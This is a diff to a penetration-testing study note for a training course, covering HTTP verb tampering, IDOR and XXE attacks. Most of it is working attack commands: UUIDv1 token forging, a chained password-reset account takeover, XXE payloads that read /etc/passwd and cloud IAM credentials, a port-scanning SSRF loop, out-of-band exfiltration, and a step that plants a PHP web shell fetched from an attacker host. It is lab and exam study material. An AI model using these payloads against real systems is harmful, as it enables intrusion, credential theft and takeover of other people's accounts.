@@ -5,7 +5,9 @@
 
 ## What is this?
 
-Three core web attack classes: HTTP Verb Tampering, IDOR, and XXE. Use alongside Burp for intercepting and manipulating requests. Pairs with [[SQL Injection]], [[File Inclusion]], [[CORS Misconfiguration]], [[CSRF Attacks]].
+Three core web attack classes: HTTP Verb Tampering, IDOR, and XXE. Use alongside Burp for intercepting and manipulating requests. Pairs with [[Class notes/HTB Academy/CPTS v2 (claude)/SQL Injection|SQL Injection]], [[Class notes/HTB Academy/CPTS v2 (claude)/File Inclusion|File Inclusion]], [[Techniques/CORS Misconfiguration|CORS Misconfiguration]], [[Techniques/CSRF Attacks|CSRF Attacks]]. Vuln-class write-ups: [[Sr Tester Role/Topics/IDOR|IDOR]], [[Sr Tester Role/Topics/API Broken Object Level Authorization|API BOLA]], [[Sr Tester Role/Topics/XXE|XXE]].
+
+> [!note] Protocol reference — XML structure, DTDs and the entity mechanism XXE abuses, and *why* parsers resolve them: [[Standards & Protocols/XML|XML]]. XXE inside signed SSO assertions: [[Techniques/OAuth-OIDC-SAML|OAuth-OIDC-SAML]].
 
 
 ---
@@ -18,6 +20,8 @@ Three core web attack classes: HTTP Verb Tampering, IDOR, and XXE. Use alongside
 | [[Tools/File Transfer/cURL\|curl]] | Verb tampering (`-X`), IDOR probing, XXE payload delivery |
 | [[Tools/Scanning/ffuf\|ffuf]] | IDOR enumeration — fuzz numeric/UUID object references |
 | [[Tools/Payloads & Shells/XXEinjector\|XXEinjector]] | Automated XXE exploitation — file read, directory listing, OOB |
+| Autorize (BApp) | Replays every request as a low-priv and an unauthenticated user — IDOR / access-control coverage at scale |
+| `guidtool` | Inspect UUIDv1s and forge candidates for a creation-time window |
 
 ---
 
@@ -34,7 +38,7 @@ curl -s -X POST http://<target>/admin/delete.php -d "id=1"
 
 # Try alternate verbs
 curl -s -X GET "http://<target>/admin/delete.php?id=1"
-curl -s -X HEAD http://<target>/admin/delete.php
+curl -s -I http://<target>/admin/delete.php        # HEAD: use -I, never -X HEAD (see warning below)
 curl -s -X PUT http://<target>/admin/delete.php
 curl -s -X DELETE "http://<target>/admin/delete.php?id=1"
 curl -s -X OPTIONS http://<target>/admin/delete.php -v   # check allowed methods
@@ -51,7 +55,8 @@ WAF/code may sanitize `POST` body but ignore other verbs:
 
 ```bash
 # Test SQLi via verb tamper — if POST is filtered but GET is not
-curl -s -X GET "http://<target>/search.php?q=1' OR '1'='1"
+# -G + --data-urlencode: a raw space in the URL makes curl exit 3 and send NOTHING
+curl -s -G --data-urlencode "q=1' OR '1'='1" "http://<target>/search.php"
 
 # If app checks verb in code:
 # if ($_SERVER['REQUEST_METHOD'] == 'POST') { sanitize($_POST['input']); }
@@ -59,13 +64,16 @@ curl -s -X GET "http://<target>/search.php?q=1' OR '1'='1"
 
 # Fuzz verbs — shell loop, NOT ffuf (see warning)
 while read -r verb; do
+  [ "$verb" = HEAD ] && m=(-I) || m=(-X "$verb")      # -X HEAD waits for a body that never comes
   printf '%-8s %s\n' "$verb" \
-    "$(curl -s -o /dev/null -w '%{http_code} %{size_download}b' -X "$verb" "http://<target>/admin.php")"
+    "$(curl -s -m 5 -o /dev/null -w '%{http_code} %{size_download}b' "${m[@]}" "http://<target>/admin.php")"
 done < /usr/share/seclists/Fuzzing/http-request-methods.txt
 ```
 
 > [!warning]
 > `ffuf -X FUZZ` does **not** fuzz methods. ffuf only substitutes the `FUZZ` keyword in the URL (`-u`), headers (`-H`), and POST data (`-d`) — in the `-X` position it sends a literal method named `FUZZ` on every request. You get responses back and it looks like it worked, but nothing was tested. Use the loop above, or Burp Intruder with the verb as the payload position.
+>
+> **`curl -X HEAD` is also a trap:** curl still waits for the body that `Content-Length` promises, so it either hangs until timeout (keep-alive servers) or exits `18` (partial transfer). Lab-checked. Use `curl -I` for HEAD.
 
 ### Burp Suite
 
@@ -126,6 +134,14 @@ for i in $(seq 1 20); do
 done
 ```
 
+**Same loop on Windows / macOS** (each line prints `id  base64  md5(base64)`; bash and PowerShell outputs lab-matched):
+
+| OS | One-liner |
+|---|---|
+| Linux | `for i in $(seq 1 20); do b=$(echo -n $i \| base64 -w0); echo "$i $b $(echo -n $b \| md5sum \| cut -d' ' -f1)"; done` |
+| macOS | `for i in $(seq 1 20); do b=$(echo -n $i \| base64); echo "$i $b $(echo -n $b \| md5 -q)"; done` (BSD `base64` has no `-w`, `md5` replaces `md5sum`; untested here) |
+| Windows (PowerShell) | `1..20 \| % { $b=[Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("$_")); $h=-join([Security.Cryptography.MD5]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($b)) \| % { $_.ToString('x2') }); "$_ $b $h" }` |
+
 ### GUID / UUID Parameters
 
 UUIDs look random but may not be — v1 UUIDs are time-based and bruteforceable in a narrow timestamp window.
@@ -139,16 +155,16 @@ UUIDs look random but may not be — v1 UUIDs are time-based and bruteforceable 
 # GET /api/invoice/3f2504e0-4f89-11d3-9a0c-0305e82c3301  ← v1 (time-based)
 # GET /api/invoice/550e8400-e29b-41d4-a716-446655440000  ← v4 (random)
 
-# UUIDv1 brute: uuid.uuid1() only stamps the CURRENT time — you can't backdate its
-# timestamp/clock-seq fields this way. To brute a known creation window, use a tool
-# that crafts those fields (e.g. guidtool / uuidv1-tools) seeded from a created_at value:
-#   guidtool -t "2026-07-21 14:30:00" -p 100 <sample-uuid>
-python3 - << 'EOF'
-import uuid
-# Illustrative only — these are all stamped at "now", not a target window:
-for i in range(5):
-    print(uuid.uuid1())
-EOF
+# UUIDv1 brute: forge candidates for a known creation window with guidtool (intruder-io).
+# A v1 UUID = timestamp + clock-seq + node (MAC); only the timestamp varies per object.
+pipx install git+https://github.com/intruder-io/guidtool
+guidtool -i <sample-uuid>                 # version, embedded time, MAC, clock-seq — confirms v1
+# -t = approx creation time (e.g. created_at, or when you triggered the reset email)
+# -p = timestamp step in 100-ns units: count the trailing 0s of "UUID timestamp" from -i
+#      across a few samples → 1 followed by that many 0s (default 10000 = 1 ms)
+# -r = ± seconds around -t (default 1)
+guidtool -t '2026-07-21 14:30:00' -p 10000 -r 3 <sample-uuid> > candidates.txt
+ffuf -w candidates.txt -u "http://<target>/reset?token=FUZZ" -mc 200
 
 # If sequential integers underlie GUIDs, often the int is still accessible:
 # GET /api/users/1 vs GET /api/users/550e8400-...
@@ -213,6 +229,47 @@ curl -s -X PUT -H "Cookie: session=<cookie>" -H "Content-Type: application/json"
 curl -s -X POST -H "Cookie: session=<cookie>" -H "Content-Type: application/json" -d '{"username":"attacker","password":"Pwn3d!","role":"web_admin"}' "http://<target>/api/users"
 ```
 
+### Password-Reset Token IDOR + Verb Tamper (all three classes chained)
+
+The CPTS Web Attacks skills-assessment shape, and a very common real-world one: the reset flow is protected, but its *inputs* leak.
+
+```bash
+# 1. IDOR in a cookie/API: your uid is 74; Intruder over uid finds the admin (52)
+curl -s -b "PHPSESSID=<you>; uid=74" "http://<target>/api.php/user/52"
+# 2. A second IDOR hands out the admin's reset token
+curl -s -b "PHPSESSID=<you>; uid=74" "http://<target>/api.php/token/52"     # → {"token":"e51a85fa-17ac-11ec-…"}
+# 3. POST reset for uid 52 → "Access denied"; the same parameters over GET aren't checked
+curl -s -b "PHPSESSID=<you>; uid=74" "http://<target>/reset.php?uid=52&token=<token>&password=<new>"
+# 4. Log in as admin → new features; one posts XML (e.g. "add event") → XXE in a reflected field
+```
+
+> [!tip] The token here is a **UUIDv1** (`…-11ec-…`; the third group starting `1` = version 1). Even without step 2's leak it would be forgeable with `guidtool` from your own reset token and the time you triggered the admin's reset (see GUID section above).
+
+### Testing Authorization at Scale: Autorize
+
+Manual ID swapping finds the bug you guessed. **Autorize** (BApp Store, Community + Pro) checks every request you make.
+
+1. **Prerequisite:** Autorize is Jython. Set the Jython standalone JAR under Burp's Python environment setting (Settings → Extensions), then install Autorize from the BApp Store.
+2. **Autorize tab → Configuration:** paste the **low-privileged** user's `Cookie:` or `Authorization:` header. It replaces the header if present, adds it if not. Leave **Check unauthenticated** on.
+3. Click **"Intercept is off"** to turn it on, then browse the app as the **high-privileged** user (admin, or user A).
+4. Every request is replayed as the low-priv user and with no credentials. The table compares lengths and marks each one **Bypassed!** (red), **Enforced!** (green) or **Is enforced???** (yellow, needs a detector).
+5. For yellow rows, add an **Enforcement Detector** (a denial string such as `Access denied`, a regex, a status/header or a length) so it can decide.
+
+> [!tip] Use two users of the **same** role (A and B) to find horizontal IDOR, and admin vs user to find vertical/function-level gaps. Turn on **Intercept requests from Repeater** to have hand-crafted requests checked too. Set the interception filter to Burp scope so static assets and third parties don't flood it.
+
+### When the Obvious ID Swap Is Blocked
+
+The server sometimes checks only the *usual* shape of the reference. Try these variations (each is a common real-world miss; test, don't assume):
+
+| Try | Example |
+|---|---|
+| Parameter pollution | `?id=74&id=52` · body `id=74&id=52` (frameworks differ on first vs last wins) |
+| JSON type/shape changes | `{"id":52}` → `{"id":"52"}`, `{"id":[52]}`, `{"id":{"id":52}}`, `{"id":74,"id":52}` |
+| Another API version or alias route | `/api/v2/users/52` blocked → `/api/v1/users/52`, `/api/users/52.json`, `/api/users/52/` |
+| Method/verb | `GET /users/52` blocked → `POST`/`PUT` with `X-HTTP-Method-Override: GET` (verb tampering above) |
+| Reference in another place | Same ID in a header (`X-User-Id`), cookie, or a nested object in a bulk/export endpoint |
+| Wildcards / lists | `/users/*`, `?ids=74,52`, GraphQL batch queries (see [[Class notes/HTB Academy/CWES Claude/Intro to GraphQL\|GraphQL]]) |
+
 ---
 
 ## XXE (XML External Entity) Injection
@@ -258,9 +315,28 @@ curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d '
 # file:///proc/net/fib_trie  (internal IPs)
 ```
 
+### XXE → RCE via PHP `expect://` (rare, but check)
+
+If the PHP **`expect`** extension is loaded, the `expect://` wrapper runs a command, so an entity becomes code execution. It's rarely installed, so treat it as a quick check, not a plan. Spaces and `|`, `>`, `{` break the URI or the XML, so use `$IFS` and keep the command simple: **fetch a shell, don't pipe one.**
+
+```bash
+# 1. Serve a web shell (port per your 8001+ convention)
+echo '<?php system($_REQUEST["cmd"]); ?>' > shell.php && python3 -m http.server 8001
+# 2. Make the target fetch it into its web root ($IFS = space; single quotes survive)
+curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" --data-binary @- <<'EOF'
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY x SYSTEM "expect://curl$IFS-O$IFS'<attacker-ip>:8001/shell.php'">]>
+<root><name>&x;</name></root>
+EOF
+# 3. Use it
+curl -s "http://<target>/shell.php?cmd=id"
+```
+
+> [!note] No output and no file? `expect` isn't loaded (the usual case). Fall back to reading config/credentials and reusing them elsewhere. Module technique; not lab-reproduced here (needs PHP built with `expect`).
+
 ### CDATA Wrap (Bypass XML Special Chars)
 
-When file content contains `<`, `>`, or `&` that break XML parsing:
+When file content contains `<` or `>` (PHP/HTML source, XML configs) that would break XML parsing. **It does not help with `&` or `%`**: both still fail inside the joined entity (lab-checked in libxml2 and Java). For those files use `php://filter` base64 (PHP) or the error-based / OOB methods below:
 
 ```bash
 # Host xxe.dtd on attacker HTTP server:
@@ -312,20 +388,27 @@ curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d '
 ```bash
 # Linux target (GNOME/yelp present on many): /usr/share/yelp/dtd/docbookx.dtd defines %ISOamso;
 # Windows target: C:\Windows\System32\wbem\xml\cim20.dtd defines %SuperClass;
-curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d '<?xml version="1.0"?>
+# EVERY % inside the redefined entity must be written &#x25; — a raw %file; there is
+# expanded too early and the parse dies ("Entity 'file' not defined").
+curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" --data-binary @- <<'EOF'
+<?xml version="1.0"?>
 <!DOCTYPE root [
   <!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
-  <!ENTITY % ISOamso "
-    <!ENTITY &#x25; file SYSTEM &#x27;file:///etc/passwd&#x27;>
-    <!ENTITY &#x25; error &#x22;<!ENTITY &#x26;#x25; x SYSTEM &#x27;file:///NONEXISTENT/%file;&#x27;>&#x22;>
-    %error; %x;
-  ">
+  <!ENTITY % ISOamso '
+    <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+    <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///NONEXISTENT/&#x25;file;&#x27;>">
+    &#x25;eval;
+    &#x25;error;
+  '>
   %local_dtd;
 ]>
-<root><name>test</name></root>'
+<root><name>test</name></root>
+EOF
 # Find a candidate DTD + its overridable entity with: locate .dtd  (Linux) — see the
 # GracefulSecurity / PayloadsAllTheThings "existing DTD files" list for known-good ones.
 ```
+
+> [!warning] **Parser-dependent.** Lab-checked 2026-12-18: Java's built-in parser (JDK 25) leaks the file in the error (`/NONEXISTENT/<contents> (No such file or directory)`). **libxml2 2.15** (PHP, Python lxml, xmllint) refuses with `PEReferences forbidden in internal subset`. Older libxml2 builds have accepted it. On a modern PHP target, prefer reflected / `php://filter` / external-DTD error-based. XXEinjector's `--localdtd` mode automates this payload.
 
 ### XInclude — When You Can't Control the DOCTYPE
 
@@ -352,7 +435,7 @@ curl -s -X POST "http://<target>/submit" \
 ```
 
 > [!tip]
-> Reach for XInclude whenever the request body isn't XML but you suspect the value lands in XML server-side — SOAP backends, report generators, and XML-based document pipelines all qualify. Requires the parser to have XInclude processing enabled, which is common in Java (`DocumentBuilderFactory.setXIncludeAware(true)`).
+> Reach for XInclude whenever the request body isn't XML but you suspect the value lands in XML server-side — SOAP backends, report generators, and XML-based document pipelines all qualify. XInclude is **off by default** in every common parser: Java's `DocumentBuilderFactory` resolved nothing until `setXIncludeAware(true)`, and libxml2 only with `XML_PARSE_XINCLUDE` / PHP `$doc->xinclude()` (lab-checked). So it lands only where the app turned it on, typically document and report pipelines. When it is on, it works even with DTDs disabled.
 
 ---
 
@@ -416,16 +499,32 @@ http.server.HTTPServer(('0.0.0.0', 8000), H).serve_forever()
 "
 ```
 
+### Java Targets: Directory Listing, and Why OOB Loses Lines
+
+Java's parser behaves differently from PHP/libxml2 in two ways that change the plan (both lab-checked on JDK 25):
+
+- **`file://` on a directory returns its listing.** `<!ENTITY x SYSTEM "file:///var/www/">` reflects the entries, one per line (libxml2 just errors "Is a directory"). That's how you map a Java box without guessing filenames; XXEinjector's `--path=/dir` automates it.
+- **Out-of-band exfil only carries single-line files.** Building `http://<you>/?data=%file;` from a multi-line file fails with `Illegal character in URL` and **nothing is sent**. `ftp://` fails the same way on a current JDK; FTP-based OOB (XXEinjector's default) only helps on older JDKs. Single-line files (`/etc/hostname`, tokens, keys you've already located) still go out.
+- **Error-based gets the whole file on both stacks:** the external-DTD error method above returned all lines (`/NONEXISTENT/line1 | line2 | line3`) in Java *and* libxml2. If errors are shown, prefer it for multi-line files.
+
+```xml
+<!-- Java directory listing (reflected) -->
+<?xml version="1.0"?>
+<!DOCTYPE r [<!ENTITY x SYSTEM "file:///opt/app/">]>
+<r><name>&x;</name></r>
+```
+
 ### SSRF via XXE
 
 ```bash
 # Internal port scan via XXE SSRF
-for port in 22 80 443 3306 8080 8443; do
-  curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d "<?xml version=\"1.0\"?>
-<!DOCTYPE root [
-  <!ENTITY ssrf SYSTEM \"http://127.0.0.1:$port/\">
-]>
-<root><name>&ssrf;</name></root>" | grep -v "Connection refused\|failed" && echo "Port $port open"
+# Compare size + time per port, then look for the outliers. Don't grep -v the errors:
+# grep -v succeeds whenever ANY line survives, so every port would print "open".
+for port in 22 80 443 3306 6379 8080 8443; do
+  printf '%-5s ' "$port"
+  curl -s -o /dev/null -w '%{http_code} %{size_download}b %{time_total}s\n' -X POST "http://<target>/submit" \
+    -H "Content-Type: application/xml" \
+    -d "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY ssrf SYSTEM \"http://127.0.0.1:$port/\">]><root><name>&ssrf;</name></root>"
 done
 
 # Cloud metadata via XXE
@@ -434,6 +533,8 @@ curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d '
   <!ENTITY meta SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">
 ]>
 <root><name>&meta;</name></root>'
+# IMDSv1 only: IMDSv2 needs a PUT for a session token + a header on every read,
+# and an entity fetch can only send a plain GET. "401" from 169.254.169.254 = IMDSv2 enforced.
 ```
 
 ### XXE via SVG Upload
@@ -508,7 +609,7 @@ curl -s -X POST "http://<target>/submit" -H "Content-Type: application/xml" -d '
 
 # Start interactsh for DNS/HTTP capture:
 interactsh-client
-# Or use Burp Collaborator (Pro): Burp menu → Burp Collaborator client → Copy to clipboard
+# Or use Burp Collaborator (Pro): the Collaborator tab → Copy to clipboard
 ```
 
 > [!tip] DNS OOB works even when firewalls block HTTP/S to external hosts. If only DNS resolves out, `SYSTEM "http://..."` still triggers a DNS lookup for the hostname even if the TCP connection is dropped.
@@ -520,18 +621,22 @@ interactsh-client
 git clone https://github.com/enjoiz/XXEinjector
 cd XXEinjector
 
-# Save request to file (from Burp) with XXEINJECT placeholder in XML body:
+# Save the request (from Burp) and put XXEINJECT where the WHOLE DTD should go —
+# XXEinjector writes the <!DOCTYPE …> there itself; don't wrap it in your own entity:
 # POST /submit HTTP/1.1
 # Host: <target>
 # Content-Type: application/xml
 #
-# <?xml version="1.0"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "XXEINJECT">]><root>&xxe;</root>
+# <?xml version="1.0"?>
+# XXEINJECT
+# <root><name>test</name></root>
 
-# File enumeration
+# Read one file (PHP target: base64 via php://filter survives any content)
 ruby XXEinjector.rb --host=<attacker-ip> --httpport=8000 --file=request.txt --path=/etc/passwd --oob=http --phpfilter
 
-# Directory listing
-ruby XXEinjector.rb --host=<attacker-ip> --httpport=8000 --file=request.txt --path=/etc/ --oob=http --enumerate
+# Enumerate a directory: just point --path at it. Default OOB is FTP, which works on any
+# stack; HTTP directory listing only works on Java < 1.7.
+ruby XXEinjector.rb --host=<attacker-ip> --file=request.txt --path=/etc
 
 # Brute force file paths
 ruby XXEinjector.rb --host=<attacker-ip> --httpport=8000 --file=request.txt --brute=/usr/share/seclists/Fuzzing/LFI/LFI-gracefulsecurity-linux.txt
@@ -550,6 +655,10 @@ ruby XXEinjector.rb --host=<attacker-ip> --httpport=8000 --file=request.txt --br
 | XXE reflected | XML input with visible output field | File read, SSRF |
 | XXE blind | XML input, no output | OOB exfil via DNS/HTTP |
 | XXE error | XML input, errors shown | File read in error message |
+| XXE local DTD | Errors shown, no outbound | File read via a DTD already on the box (Java; not current libxml2) |
+| XXE `expect://` | PHP with `expect` loaded | RCE (rare) |
+| XInclude | Value lands in server-side XML, no DOCTYPE control | File read / SSRF where XInclude is enabled |
+| IDOR + reset flow | Reset token or uid exposed by API/cookie | Account takeover |
 
 ---
 
@@ -598,5 +707,5 @@ curl -s -X POST "http://<target>/endpoint" -H "Content-Type: application/xml" -d
 ---
 
 *Created: 2026-03-04*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-12-18*
+*Model: claude-opus-5-5*
